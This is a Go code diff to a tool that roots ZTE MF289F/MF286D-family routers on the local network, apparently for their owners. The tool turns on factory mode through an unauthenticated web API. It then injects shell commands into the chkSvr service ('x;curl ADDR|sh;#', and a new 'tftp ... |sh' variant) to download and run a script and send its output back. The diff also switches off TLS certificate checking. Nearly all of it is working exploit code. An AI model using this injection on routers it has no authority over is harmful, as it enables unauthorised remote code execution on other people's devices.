@@ -2,7 +2,8 @@
 // When chkSvr (TCP 3535) is not yet running, it enables factory mode via the
 // unauthenticated stock HTTP API, then uses the 0xd1 shell injection only to
 // download a temporary command script. Command output returns over a short-lived,
-// source-restricted HTTP listener. No files or services are installed persistently.
+// source-restricted HTTP listener, or TFTP on firmware without curl. No files or
+// services are installed persistently.
 package stockroot
 
 import (
@@ -10,6 +11,7 @@ import (
 	"context"
 	"crypto/md5"
 	"crypto/sha256"
+	"crypto/tls"
 	"encoding/hex"
 	"encoding/json"
 	"errors"
@@ -35,6 +37,7 @@ const (
 	DefaultRouterIP         = "192.168.0.1"
 	DefaultChkSvrPort       = 3535
 	DefaultHTTPPort         = 80
+	DefaultHTTPSPort        = 443
 	SupportedFirmware       = "CR_VDFDEMF289FV1.0.0B08"
 	SupportedMF286DFirmware = "Nordic_MF286D_B14"
 	MF286DModemWikiURL      = "https://openwrt.org/toh/zte/mf286d#internal_modem"
@@ -55,6 +58,7 @@ var (
 	ErrFactoryModeStillOn = errors.New("factory mode is still on")
 
 	errWebAPI            = errors.New("stock web API")
+	errNoCurl            = errors.New("this stock firmware has no curl")
 	errChkSvrReadTimeout = errors.New("chkSvr response timed out")
 	factoryModeWait      = 6 * time.Second
 )
@@ -79,6 +83,7 @@ type Config struct {
 	LocalIP        string
 	ChkSvrPort     int
 	HTTPPort       int
+	HTTPSPort      int
 	CommandTimeout time.Duration
 }
 
@@ -102,8 +107,10 @@ type ProbeReport struct {
 
 // Client implements transport.Runner and transport.Uploader over chkSvr TCP 3535.
 type Client struct {
-	cfg Config
-	mu  sync.Mutex
+	cfg     Config
+	mu      sync.Mutex
+	useTFTP bool        // the stock firmware has tftp but no curl; guarded by mu
+	https   atomic.Bool // the stock web API answers only over HTTPS
 }
 
 // NewClient creates a direct LAN chkSvr client with conservative defaults.
@@ -118,6 +125,9 @@ func NewClient(cfg Config) *Client {
 	}
 	if cfg.HTTPPort <= 0 {
 		cfg.HTTPPort = DefaultHTTPPort
+	}
+	if cfg.HTTPSPort <= 0 {
+		cfg.HTTPSPort = DefaultHTTPSPort
 	}
 	if cfg.CommandTimeout <= 0 {
 		cfg.CommandTimeout = 30 * time.Minute
@@ -199,25 +209,62 @@ func sha256HexUpper(s string) string {
 	return strings.ToUpper(hex.EncodeToString(sum[:]))
 }
 
-func (c *Client) httpBaseURL() string {
-	if c.cfg.HTTPPort == DefaultHTTPPort {
-		return "http://" + c.cfg.RouterIP
+func (c *Client) webBaseURL() string {
+	scheme, port, standard := "http", c.cfg.HTTPPort, DefaultHTTPPort
+	if c.https.Load() {
+		scheme, port, standard = "https", c.cfg.HTTPSPort, DefaultHTTPSPort
 	}
-	return "http://" + net.JoinHostPort(c.cfg.RouterIP, strconv.Itoa(c.cfg.HTTPPort))
+	if port == standard {
+		return scheme + "://" + c.cfg.RouterIP
+	}
+	return scheme + "://" + net.JoinHostPort(c.cfg.RouterIP, strconv.Itoa(port))
+}
+
+// newWebClient returns a client for the stock web API. Routers that offer it
+// over HTTPS use a self-signed certificate which doesn't name their address,
+// so there is nothing to verify it against. Without the check, HTTPS is still
+// no weaker than the plain HTTP other models use on the same LAN.
+func newWebClient() *http.Client {
+	return &http.Client{
+		Transport: &http.Transport{
+			Proxy:             nil,
+			DialContext:       (&net.Dialer{Timeout: 5 * time.Second}).DialContext,
+			TLSClientConfig:   &tls.Config{InsecureSkipVerify: true},
+			DisableKeepAlives: true,
+		},
+	}
+}
+
+func (c *Client) webGet(ctx context.Context, httpClient *http.Client, path string) (*http.Response, error) {
+	base := c.webBaseURL()
+	req, err := http.NewRequestWithContext(ctx, http.MethodGet, base+path, nil)
+	if err != nil {
+		return nil, err
+	}
+	req.Header.Set("Referer", base+"/index.html")
+	return httpClient.Do(req)
 }
 
 func (c *Client) goformGet(ctx context.Context, httpClient *http.Client, cmd string) (string, error) {
-	u := c.httpBaseURL() + "/goform/goform_get_cmd_process?isTest=false&cmd=" + url.QueryEscape(cmd)
-	req, err := http.NewRequestWithContext(ctx, http.MethodGet, u, nil)
-	if err != nil {
-		return "", err
+	path := "/goform/goform_get_cmd_process?isTest=false&cmd=" + url.QueryEscape(cmd)
+	resp, err := c.webGet(ctx, httpClient, path)
+	if err != nil && ctx.Err() == nil && !c.https.Load() {
+		// Some firmware, such as the MF297D B18, closes plain HTTP connections
+		// without an answer and serves the same API over HTTPS.
+		c.https.Store(true)
+		httpErr := err
+		if resp, err = c.webGet(ctx, httpClient, path); err != nil {
+			c.https.Store(false)
+			err = fmt.Errorf("%w (HTTPS: %v)", httpErr, err)
+		}
 	}
-	req.Header.Set("Referer", c.httpBaseURL()+"/index.html")
-	resp, err := httpClient.Do(req)
 	if err != nil {
 		return "", err
 	}
 	defer resp.Body.Close()
+	if resp.Request.URL.Scheme == "https" {
+		c.https.Store(true) // also after a redirect
+	}
 	body, err := io.ReadAll(io.LimitReader(resp.Body, 64*1024))
 	if err != nil {
 		return "", err
@@ -242,8 +289,7 @@ func (c *Client) goformGet(ctx context.Context, httpClient *http.Client, cmd str
 func (c *Client) ReadWebFirmware(ctx context.Context) (string, error) {
 	httpCtx, cancel := context.WithTimeout(ctx, 5*time.Second)
 	defer cancel()
-	httpClient := &http.Client{Transport: &http.Transport{Proxy: nil, DisableKeepAlives: true}}
-	return c.goformGet(httpCtx, httpClient, "cr_version")
+	return c.goformGet(httpCtx, newWebClient(), "cr_version")
 }
 
 // EnableFactoryMode activates chkSvr (TCP 3535) via the unauthenticated stock
@@ -294,16 +340,7 @@ func (c *Client) changeMode(ctx context.Context, mode string) error {
 	httpCtx, cancel := context.WithTimeout(ctx, 15*time.Second)
 	defer cancel()
 
-	httpClient := &http.Client{
-		Transport: &http.Transport{
-			Proxy: nil,
-			DialContext: (&net.Dialer{
-				Timeout: 5 * time.Second,
-			}).DialContext,
-			DisableKeepAlives: true,
-		},
-	}
-
+	httpClient := newWebClient()
 	get := func(cmd, step string) (string, error) {
 		val, err := c.goformGet(httpCtx, httpClient, cmd)
 		if errors.Is(err, errWebAPI) {
@@ -343,12 +380,13 @@ func (c *Client) changeMode(ctx context.Context, mode string) error {
 
 func (c *Client) postChangeMode(ctx context.Context, httpClient *http.Client, mode, ad string) (string, error) {
 	formBody := "isTest=false&goformId=CHANGE_MODE&change_mode=" + mode + "&AD=" + url.QueryEscape(ad)
-	u := c.httpBaseURL() + "/goform/goform_set_cmd_process"
+	base := c.webBaseURL()
+	u := base + "/goform/goform_set_cmd_process"
 	req, err := http.NewRequestWithContext(ctx, http.MethodPost, u, strings.NewReader(formBody))
 	if err != nil {
 		return "", err
 	}
-	req.Header.Set("Referer", c.httpBaseURL()+"/index.html")
+	req.Header.Set("Referer", base+"/index.html")
 	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
 
 	resp, err := httpClient.Do(req)
@@ -485,8 +523,9 @@ type commandResult struct {
 }
 
 type callbackServer struct {
-	ln         net.Listener
-	srv        *http.Server
+	closer     io.Closer
+	addr       string
+	payload    string // chkSvr injection that fetches and runs the script
 	routerIP   net.IP
 	token      string
 	script     []byte
@@ -502,59 +541,82 @@ type callbackServer struct {
 	marker     *regexp.Regexp
 }
 
-func newCallbackServer(cfg Config, command, token string, dst io.Writer, combineStderr bool) (*callbackServer, string, error) {
+func newCallbackServer(cfg Config, command, token string, dst io.Writer, combineStderr, useTFTP bool) (*callbackServer, error) {
 	localIP := cfg.LocalIP
 	if localIP == "" {
 		var err error
 		localIP, err = transport.LocalIPForTarget(cfg.RouterIP)
 		if err != nil {
-			return nil, "", err
+			return nil, err
 		}
 	}
 	if net.ParseIP(localIP) == nil || net.ParseIP(localIP).To4() == nil {
-		return nil, "", fmt.Errorf("local callback address %q is not an IPv4 address", localIP)
+		return nil, fmt.Errorf("local callback address %q is not an IPv4 address", localIP)
 	}
 	routerIP := net.ParseIP(cfg.RouterIP)
 	if routerIP == nil || routerIP.To4() == nil {
-		return nil, "", fmt.Errorf("router address %q is not an IPv4 address", cfg.RouterIP)
+		return nil, fmt.Errorf("router address %q is not an IPv4 address", cfg.RouterIP)
 	}
-	ln, err := net.Listen("tcp4", net.JoinHostPort(localIP, "0"))
-	if err != nil {
-		return nil, "", fmt.Errorf("listen for router callback on %s:0: %w", localIP, err)
-	}
-	baseURL := "http://" + ln.Addr().String()
-	cmdLine := "sh -c " + transport.ShellQuote(command) + " 2>/dev/null\n"
-	groupEnd := "} | "
-	if combineStderr {
-		cmdLine = "sh -c " + transport.ShellQuote(command) + "\n"
-		groupEnd = "} 2>&1 | "
-	}
-	script := "PATH=/sbin:/usr/sbin:/bin:/usr/bin; export PATH\n" +
-		"{\n" +
-		cmdLine +
-		"rc=$?\n" +
-		"printf '\\n" + token + "%d\\n' \"$rc\"\n" +
-		groupEnd + "curl -fsSL -H " + transport.ShellQuote("X-MF289F-Token: "+token) +
-		" -T- " + transport.ShellQuote(baseURL+"/result") + "\n"
-
 	c := &callbackServer{
-		ln:       ln,
 		routerIP: routerIP,
 		token:    token,
-		script:   []byte(script),
 		dst:      dst,
 		md5:      md5.New(),
 		sha256:   sha256.New(),
 		resultCh: make(chan commandResult, 1),
 		marker:   regexp.MustCompile(`\n` + token + `([0-9]{1,3})\n$`),
 	}
-	c.srv = &http.Server{Handler: c, ReadHeaderTimeout: 15 * time.Second}
-	go func() { _ = c.srv.Serve(ln) }()
-	return c, ln.Addr().String(), nil
+	var (
+		ln  net.Listener
+		pc  net.PacketConn
+		put string
+		err error
+	)
+	if useTFTP {
+		pc, err = net.ListenPacket("udp4", net.JoinHostPort(localIP, "0"))
+	} else {
+		ln, err = net.Listen("tcp4", net.JoinHostPort(localIP, "0"))
+	}
+	if err != nil {
+		return nil, fmt.Errorf("listen for router callback on %s:0: %w", localIP, err)
+	}
+	if useTFTP {
+		port := strconv.Itoa(pc.LocalAddr().(*net.UDPAddr).Port)
+		c.closer, c.addr = pc, pc.LocalAddr().String()+"/udp"
+		c.payload = "x;tftp -gl- -r" + tftpScriptName + " " + localIP + " " + port + "|sh;#"
+		put = "tftp -pl- -r" + token + " " + localIP + " " + port
+	} else {
+		c.addr = ln.Addr().String()
+		// This is the exact live-verified DE B08 0xd1 injection primitive.
+		c.payload = "x;curl " + c.addr + "|sh;#"
+		put = "curl -fsSL -H " + transport.ShellQuote("X-MF289F-Token: "+token) +
+			" -T- " + transport.ShellQuote("http://"+c.addr+"/result")
+	}
+	cmdLine := "sh -c " + transport.ShellQuote(command) + " 2>/dev/null\n"
+	groupEnd := "} | "
+	if combineStderr {
+		cmdLine = "sh -c " + transport.ShellQuote(command) + "\n"
+		groupEnd = "} 2>&1 | "
+	}
+	c.script = []byte("PATH=/sbin:/usr/sbin:/bin:/usr/bin; export PATH\n" +
+		"{\n" +
+		cmdLine +
+		"rc=$?\n" +
+		"printf '\\n" + token + "%d\\n' \"$rc\"\n" +
+		groupEnd + put + "\n")
+
+	if useTFTP {
+		go c.serveTFTP(pc)
+	} else {
+		srv := &http.Server{Handler: c, ReadHeaderTimeout: 15 * time.Second}
+		c.closer = srv
+		go func() { _ = srv.Serve(ln) }()
+	}
+	return c, nil
 }
 
 func (c *callbackServer) close() {
-	_ = c.srv.Close()
+	_ = c.closer.Close()
 }
 
 func (c *callbackServer) finish(res *transport.ShellResult, err error) {
@@ -570,6 +632,11 @@ func (c *callbackServer) validRemote(r *http.Request) bool {
 	}
 	ip := net.ParseIP(host)
 	return ip != nil && ip.Equal(c.routerIP)
+}
+
+func (c *callbackServer) isRouter(addr net.Addr) bool {
+	udp, ok := addr.(*net.UDPAddr)
+	return ok && udp.IP.Equal(c.routerIP)
 }
 
 func (c *callbackServer) emit(p []byte) error {
@@ -677,6 +744,20 @@ func (c *callbackServer) ServeHTTP(w http.ResponseWriter, r *http.Request) {
 	}
 }
 
+// has asks the router's shell whether it has a command. chkSvr returns the exit
+// status, so this needs no callback.
+func (c *Client) has(ctx context.Context, name string) (bool, error) {
+	resp, err := c.request(ctx, 0xd1, []byte("x;type "+name+";#"))
+	if err != nil {
+		return false, err
+	}
+	return resp[0] == 0xd1 && resp[1] == 0, nil
+}
+
+func noCallbackError(addr string, err error) error {
+	return fmt.Errorf("%w on %s (allow inbound connections in your firewall, e.g. Windows Firewall, ufw, or nftables, or check local IP): %w", ErrNoCallback, addr, err)
+}
+
 func (c *Client) runCommand(ctx context.Context, command string, dst io.Writer, combineStderr bool) (*transport.ShellResult, error) {
 	if strings.ContainsRune(command, 0) {
 		return nil, errors.New("router command contains NUL byte")
@@ -689,26 +770,42 @@ func (c *Client) runCommand(ctx context.Context, command string, dst io.Writer, 
 		ctx, cancel = context.WithTimeout(ctx, c.cfg.CommandTimeout)
 		defer cancel()
 	}
+	res, err := c.runCallback(ctx, command, dst, combineStderr)
+	if errors.Is(err, errNoCurl) && !c.useTFTP {
+		ok, hasErr := c.has(ctx, "tftp")
+		if hasErr != nil {
+			return nil, hasErr
+		}
+		if !ok {
+			return nil, fmt.Errorf("%w: %w and no tftp either", ErrAccessDenied, err)
+		}
+		c.useTFTP = true
+		return c.runCallback(ctx, command, dst, combineStderr)
+	}
+	return res, err
+}
+
+// runCallback runs one command whose script and output travel over curl or
+// tftp. It returns errNoCurl if nothing ran because the router has no curl.
+func (c *Client) runCallback(ctx context.Context, command string, dst io.Writer, combineStderr bool) (*transport.ShellResult, error) {
 	start := time.Now()
 	token, err := transport.RandomHex(16)
 	if err != nil {
 		return nil, err
 	}
-	callback, callbackAddr, err := newCallbackServer(c.cfg, command, token, dst, combineStderr)
+	callback, err := newCallbackServer(c.cfg, command, token, dst, combineStderr, c.useTFTP)
 	if err != nil {
 		return nil, err
 	}
 	defer callback.close()
 
-	// This is the exact live-verified DE B08 0xd1 injection primitive.
-	payload := []byte("x;curl " + callbackAddr + "|sh;#")
-	if len("dd if=/dev/mtd6 of=/var/dump.bin bs=")+len(payload) > chkCommandBufferLen {
+	if len("dd if=/dev/mtd6 of=/var/dump.bin bs=")+len(callback.payload) > chkCommandBufferLen {
 		return nil, errors.New("exploit payload exceeds the 80-byte chkSvr command buffer")
 	}
-	resp, err := c.request(ctx, 0xd1, payload)
+	resp, err := c.request(ctx, 0xd1, []byte(callback.payload))
 	if err != nil {
 		if errors.Is(err, errChkSvrReadTimeout) && callback.getSeen.Load() == 0 {
-			return nil, fmt.Errorf("%w on %s (allow inbound connections in your firewall, e.g. Windows Firewall, ufw, or nftables, or check local IP): %w", ErrNoCallback, callbackAddr, context.DeadlineExceeded)
+			return nil, noCallbackError(callback.addr, context.DeadlineExceeded)
 		}
 		return nil, err
 	}
@@ -719,10 +816,26 @@ func (c *Client) runCommand(ctx context.Context, command string, dst io.Writer, 
 		return nil, fmt.Errorf("%w: chkSvr command transport failed with status 0x%02x", ErrAccessDenied, resp[1])
 	}
 
+	// chkSvr answers after the command has ended. A script that was not fetched
+	// by then means a blocked connection or a missing download tool.
+	var ended <-chan time.Time
+	if c.useTFTP {
+		if callback.getSeen.Load() == 0 {
+			return nil, noCallbackError(callback.addr, errors.New("the TFTP request did not arrive"))
+		}
+		ended = time.After(tftpResultWait)
+	} else if callback.getSeen.Load() == 0 {
+		if ok, err := c.has(ctx, "curl"); err == nil && !ok {
+			return nil, errNoCurl
+		}
+	}
+
 	select {
+	case <-ended:
+		return nil, errors.New("router command ended without returning its output over TFTP")
 	case <-ctx.Done():
 		if errors.Is(ctx.Err(), context.DeadlineExceeded) && callback.getSeen.Load() == 0 {
-			return nil, fmt.Errorf("%w on %s (allow inbound connections in your firewall, e.g. Windows Firewall, ufw, or nftables, or check local IP): %w", ErrNoCallback, callbackAddr, ctx.Err())
+			return nil, noCallbackError(callback.addr, ctx.Err())
 		}
 		return nil, ctx.Err()
 	case result := <-callback.resultCh:
@@ -792,6 +905,9 @@ func (c *Client) upload(ctx context.Context, remotePath string, register func(*t
 	res, err := c.runCommand(ctx, cmd, io.Discard, true)
 	if err != nil {
 		return err
+	}
+	if res.ExitCode != 0 && c.useTFTP {
+		return fmt.Errorf("%w, which copying files to the router needs", errNoCurl)
 	}
 	if res.ExitCode != 0 {
 		return fmt.Errorf("router upload exited with status %d", res.ExitCode)
